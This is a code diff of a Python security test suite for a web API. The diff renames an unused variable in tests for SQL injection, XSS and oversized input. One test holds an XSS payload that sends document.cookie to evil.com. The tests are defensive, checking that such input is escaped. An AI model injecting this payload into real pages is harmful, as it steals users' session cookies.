@@ -73,7 +73,7 @@ class TestSQLInjection:
         self, client: TestClient, db_session: Session
     ) -> None:
         """Test SQL injection in search/filter query parameters."""
-        user, headers = create_authenticated_user(client, db_session)
+        _, headers = create_authenticated_user(client, db_session)
 
         # Testing in monitoring name search (if implemented)
         for payload in self.SQL_INJECTION_PAYLOADS:
@@ -92,7 +92,7 @@ class TestSQLInjection:
         self, client: TestClient, db_session: Session
     ) -> None:
         """Test that SQL in monitoring name is treated as literal text."""
-        user, headers = create_authenticated_user(client, db_session)
+        _, headers = create_authenticated_user(client, db_session)
 
         for _idx, payload in enumerate(self.SQL_INJECTION_PAYLOADS[:3]):  # Test first 3
             data = {
@@ -139,7 +139,7 @@ class TestXSSVulnerabilities:
 
     def test_xss_in_user_name(self, client: TestClient, db_session: Session) -> None:
         """Test that XSS payloads in user name are properly escaped."""
-        user, headers = create_authenticated_user(client, db_session)
+        _, headers = create_authenticated_user(client, db_session)
 
         for payload in self.XSS_PAYLOADS:
             r = client.patch(
@@ -162,7 +162,7 @@ class TestXSSVulnerabilities:
         self, client: TestClient, db_session: Session
     ) -> None:
         """Test that XSS payloads in monitoring name are properly handled."""
-        user, headers = create_authenticated_user(client, db_session)
+        _, headers = create_authenticated_user(client, db_session)
 
         for idx, payload in enumerate(self.XSS_PAYLOADS[:3]):  # Test first 3
             data = {
@@ -183,7 +183,7 @@ class TestXSSVulnerabilities:
         self, client: TestClient, db_session: Session
     ) -> None:
         """Test that XSS payloads in monitoring definition are handled."""
-        user, headers = create_authenticated_user(client, db_session)
+        _, headers = create_authenticated_user(client, db_session)
 
         payload = (
             "<script>document.location='http://evil.com/'+document.cookie</script>"
@@ -295,7 +295,7 @@ class TestInputValidation:
         self, client: TestClient, db_session: Session
     ) -> None:
         """Test that extremely large inputs are rejected."""
-        user, headers = create_authenticated_user(client, db_session)
+        _, headers = create_authenticated_user(client, db_session)
 
         # Very large name
         large_name = "A" * 100000
